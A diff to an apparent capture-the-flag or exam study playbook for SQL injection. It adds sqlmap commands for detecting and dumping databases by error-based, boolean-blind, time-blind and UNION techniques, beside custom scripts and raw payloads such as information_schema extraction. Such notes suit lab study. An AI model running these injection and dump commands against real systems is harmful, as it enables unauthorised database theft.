@@ -8,6 +8,9 @@ Big picture: [06-sqli/README](../06-sqli/README.md). Each step's output is the i
 python scripts/sqli/sqli_probe.py "$T/search?q=FUZZ"                       # GET
 python scripts/sqli/sqli_probe.py $T/login --data "username=FUZZ&password=x" # POST
 python scripts/sqli/sqli_probe.py "$T/photo/FUZZ" --base 1                  # numeric path
+sqlmap -u "$T/search?q=a" --batch                                          # standard tool (same 3 cases:
+sqlmap -u "$T/login" --data "username=a&password=x" -p username --batch    #  GET, POST, path with *)
+sqlmap -u "$T/photo/1*" --batch
 ```
 By hand: baseline `bolt` → break `bolt'` → repair `bolt''`. Numeric: `1` vs `2-1` vs `1'`.
 
@@ -43,9 +46,9 @@ Detail: [auth-bypass](../06-sqli/auth-bypass.md)
 | What you observe | Technique | Next step |
 |---|---|---|
 | query **rows printed** (list, table, detail) | UNION | §5 |
-| **DB error text** printed | error-based | `python scripts/sqli/error_extract.py "$T/search?q={}" --prefix "%' AND " --query "SELECT …"` → [error-based](../06-sqli/error-based.md) (sqli2) |
-| only true/false differ (count, "found", a row, length) | boolean blind | `blind_bool.py --template "zzz' OR ({cond})-- " --true-regex …` → [boolean-blind](../06-sqli/boolean-blind.md) (sqli4, sqli5) |
-| same page, `SLEEP(2)` is 2 s slower | time blind | `blind_time.py` → [time-blind](../06-sqli/time-blind.md) |
+| **DB error text** printed | error-based | `python scripts/sqli/error_extract.py "$T/search?q={}" --prefix "%' AND " --query "SELECT …"`, or `sqlmap -u "$T/search?q=a" -p q --technique=E --batch --dump` → [error-based](../06-sqli/error-based.md) (sqli2) |
+| only true/false differ (count, "found", a row, length) | boolean blind | `blind_bool.py --template "zzz' OR ({cond})-- " --true-regex …`, or `sqlmap … --technique=B --string '<true text>' --dump` → [boolean-blind](../06-sqli/boolean-blind.md) (sqli4, sqli5) |
+| same page, `SLEEP(2)` is 2 s slower | time blind | `blind_time.py`, or `sqlmap … --technique=T --dump` → [time-blind](../06-sqli/time-blind.md) |
 | input is **saved** (guestbook, signup, comment) | INSERT/UPDATE | shape it: `x', (SELECT …))-- ` → [insert-update](../06-sqli/insert-update.md) (sqli6: time) |
 | the app **uses** a value from the row (fetches a URL, sends mail) | out-of-band | UNION a URL you control → [out-of-band](../06-sqli/out-of-band.md) (sqli7) |
 
@@ -58,7 +61,8 @@ Detail: [auth-bypass](../06-sqli/auth-bypass.md)
 | d. tables | MySQL `GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=database()` · SQLite `group_concat(name) FROM sqlite_master WHERE type='table'` | table names → e |
 | e. columns | MySQL `…columns WHERE table_name='vault'` · SQLite `sql FROM sqlite_master WHERE name='vault'` | column names → f |
 | f. rows | `GROUP_CONCAT(CONCAT_WS('~',col1,col2) SEPARATOR ' ;; ') FROM vault` | data → `flag{`? |
-Automate all of it: `python scripts/sqli/union_dump.py "$T/search?q={}" --prefix "zzz'" --comment "-- -" --dbms mysql --dump-all`
+Automate all of it: `python scripts/sqli/union_dump.py "$T/search?q={}" --prefix "zzz'" --comment "-- -" --dbms mysql --dump-all`,
+or `sqlmap -u "$T/search?q=a" -p q --technique=U --batch --dump-all --exclude-sysdbs`
 Detail: [union-based](../06-sqli/union-based.md) (sqli3, mt3)
 
 ## 6. Dump **everything** (where the exam was lost)
